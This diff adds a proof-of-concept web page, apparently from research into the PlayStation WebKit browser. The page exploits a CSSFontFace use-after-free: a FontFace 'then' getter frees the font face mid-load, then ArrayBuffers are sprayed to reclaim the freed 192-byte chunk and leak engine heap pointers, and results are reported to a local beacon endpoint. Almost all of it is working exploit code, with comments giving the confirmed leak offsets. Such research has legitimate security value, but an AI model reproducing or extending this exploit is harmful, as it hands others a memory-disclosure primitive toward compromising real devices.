@@ -1,0 +1,178 @@
+<!DOCTYPE html>
+<html><head><meta charset="utf-8">
+<meta http-equiv="Cache-Control" content="no-cache,no-store,must-revalidate">
+<title>V696 CSSFontFace reclaim leak</title></head>
+<body><pre id="out">V696 - can a freed CSSFontFace 192B chunk be reclaimed by an ArrayBuffer and leak engine pointers?</pre>
+<script>
+/* V696  (port of the 14.10 p563 result, docs/FONTFACE_RECLAIM_LEAK_14_10.md)
+ *
+ * Trigger: FontFaceSet::load() -> CSSFontFace::setStatus(Success) ->
+ *   iterateClients() -> FontFace::fontStateChanged() resolves m_loadedPromise and
+ *   the thenable check fires our FontFace.prototype.then getter synchronously.
+ *   Inside the getter we remove the victim @font-face style element and drop the
+ *   face from document.fonts; the CSSFontFace (192B FastMalloc chunk) is freed.
+ *   Before returning we allocate 13 size classes x 8 ArrayBuffers and keep them.
+ *   ArrayBuffer data is zero-filled at allocation, so any non-zero byte read back
+ *   later was written by the engine continuation that still uses the freed object.
+ *
+ * 14.10 result: a 192B buffer took the chunk; +0x00=1 (refcount),
+ *   +0x58 and +0x68 = live heap pointers (WeakHashSet impl / WeakPtr impl).
+ * That is a JS-only heap address disclosure on firmware where USE_ISO_MALLOC is
+ * off for the PlayStation port (CSSFontFace is FastMalloc, not IsoHeap).
+ *
+ * Our own docs (CONFIRMED_VULNS #2 / DEAD_ENDS) call this path DoS-only because
+ * the write lands in a 192B class with "no other occupant". This probe retests
+ * the *reader* half: can an ArrayBuffer actually take the chunk on 14.20.
+ *
+ * op=free : trigger with styleEl.remove() + face delete  (the leak case)
+ * op=ctl  : identical allocations, NO removal              (control, must be clean)
+ * op=reset: clear once-guards
+ *
+ * No beacon, string, or XHR runs between the free and the allocations.
+ * One successful reclaim can wedge load() for the rest of the WebProcess, so the
+ * whole op is once-guarded.
+ */
+'use strict';
+var PARAM = {};
+try {
+  var parts = location.search.replace(/^\?/, '').split('&');
+  for (var qi = 0; qi < parts.length; qi++) {
+    if (!parts[qi]) continue;
+    var kv = parts[qi].split('=');
+    PARAM[kv[0]] = decodeURIComponent(kv[1] || '');
+  }
+} catch (e) {}
+
+var MODE = PARAM.op || 'free';
+var O = document.getElementById('out');
+function say(s) { O.textContent += '\n' + s; }
+
+function st() {
+  try { if (window.localStorage) return window.localStorage; } catch (e) {}
+  try { if (window.sessionStorage) return window.sessionStorage; } catch (e) {}
+  return null;
+}
+var ST = st();
+function stGet(k) { try { return ST ? ST.getItem(k) : null; } catch (e) { return null; } }
+function stSet(k, v) { try { if (ST) ST.setItem(k, v); } catch (e) {} }
+
+function bks(tag, body) {
+  var u = '/beacon/V696-' + tag + '?d=' + encodeURIComponent(String(body == null ? '' : body).slice(0, 700)) + '&t=' + Date.now() + '&s=1';
+  try { var x = new XMLHttpRequest(); x.open('GET', u, false); x.send(null); } catch (e) {}
+}
+function clearOnce() {
+  var n = 0, pref = ['v694c_', 'v695c_', 'v696c_'];
+  try {
+    var keys = [];
+    for (var k = 0; k < ST.length; k++) keys.push(ST.key(k));
+    for (var j = 0; j < keys.length; j++) {
+      for (var p = 0; p < pref.length; p++) {
+        if (keys[j] && keys[j].indexOf(pref[p]) === 0) { ST.removeItem(keys[j]); n++; break; }
+      }
+    }
+  } catch (e) {}
+  return n;
+}
+
+if (MODE === 'reset' || PARAM.reset === '1') {
+  bks('ORESET', 'cleared=' + clearOnce());
+  say('all guards cleared. Reload the index.');
+  bks('OSTEP', 'op=reset,done=1');
+} else {
+  var onceKey = 'v696c_' + MODE;
+  var once = PARAM.once === '1';
+  var blocked = false;
+  if (once) {
+    if (stGet(onceKey) === '1') blocked = true;
+    else stSet(onceKey, '1');
+  }
+
+  if (blocked) {
+    bks('OBLOCK', 'op=' + MODE);
+    say('BLOCKED (tap RESET)');
+  } else {
+    bks('OBOOT', 'op=' + MODE + ',once=' + (once ? 1 : 0));
+
+    var SIZES = [64, 96, 128, 160, 192, 224, 256, 320, 384, 512, 768, 1024, 2048];
+    var K = 8;
+    var styleEl = null;
+    var firedHere = false;
+    var done = false;
+    var map = [];
+    var trigger = (MODE === 'free');
+
+    function hx(v) { return ('0' + v.toString(16)).slice(-2); }
+
+    say('ua=' + navigator.userAgent);
+    say('mode=' + MODE + '  FontFace=' + (typeof window.FontFace));
+    say('remove=' + trigger + '  sizes=' + SIZES.length + ' x ' + K);
+
+    function setup() {
+      var A = new FontFace('f0', 'local(Helvetica)', { unicodeRange: 'U+0041' });
+      document.fonts.add(A);
+      void A.loaded;
+      window.__alive = [A];
+      styleEl = document.createElement('style');
+      styleEl.textContent = "@font-face { font-family: s0; src: local(Arial); unicode-range: U+0042; }";
+      document.head.appendChild(styleEl);
+      bks('SETUP', 'remove=' + trigger);
+      firedHere = false;
+      Object.defineProperty(FontFace.prototype, 'then', {
+        configurable: true,
+        get: function () {
+          if (firedHere) return undefined;
+          firedHere = true;
+          if (trigger) {
+            if (styleEl) { styleEl.remove(); styleEl.textContent = ''; styleEl = null; }
+            try { document.fonts.delete(this); } catch (e) {}
+            try { document.body.offsetHeight; } catch (e) {}
+          }
+          map = [];
+          for (var si = 0; si < SIZES.length; si++) {
+            var size = SIZES[si];
+            for (var k = 0; k < K; k++) {
+              var ab = new ArrayBuffer(size);
+              map.push({ size: size, view: new Uint8Array(ab) });
+            }
+          }
+          if (trigger) { try { document.fonts.check('1em s0'); } catch (e) {} }
+          return undefined;
+        },
+        set: function () {}
+      });
+      bks('LOAD-CALLED', 'remove=' + trigger);
+      document.fonts.load('1em f0, s0', 'AB').then(function () { bks('RESOLVED', 'remove=' + trigger); }, function (e) { bks('REJECTED', String(e && e.name)); });
+      setTimeout(scan, 80);
+      setTimeout(function () { if (!done) scan(); }, 500);
+      setTimeout(function () { if (!done) { done = true; bks('NOSCAN', 'fired=' + (firedHere ? 1 : 0)); } }, 1600);
+    }
+
+    function scan() {
+      if (done) return;
+      if (!map.length) return;
+      done = true;
+      var out = [];
+      for (var i = 0; i < map.length; i++) {
+        var v = map[i].view, n = 0, first = -1;
+        for (var j = 0; j < v.length; j++) if (v[j] !== 0) { n++; if (first < 0) first = j; }
+        if (n) {
+          var s = '';
+          var stop = Math.min(v.length, first + 32);
+          for (var j = first; j < stop; j++) s += hx(v[j]);
+          out.push('b' + i + '-s' + map[i].size + '-o' + first + '-n' + n + '-' + s);
+        }
+      }
+      if (!out.length) { bks('ALL-CLEAN', 'n=' + map.length + ',fired=' + (firedHere ? 1 : 0) + ',remove=' + trigger); say('ALL-CLEAN (' + map.length + ')'); }
+      else { bks('HIT', out.join('_')); say('HIT: ' + out.join(' ')); }
+      bks('OSTEP', 'op=' + MODE + ',done=1');
+    }
+
+    function run() {
+      try { setup(); } catch (e) { bks('SETUP-ERR', String(e && e.name) + ':' + String(e && e.message).slice(0, 60)); bks('OSTEP', 'op=' + MODE + ',done=1'); }
+    }
+    if (document.readyState === 'complete' || document.readyState === 'interactive') setTimeout(run, 0);
+    else document.addEventListener('DOMContentLoaded', run);
+  }
+}
+</script>
+</body></html>
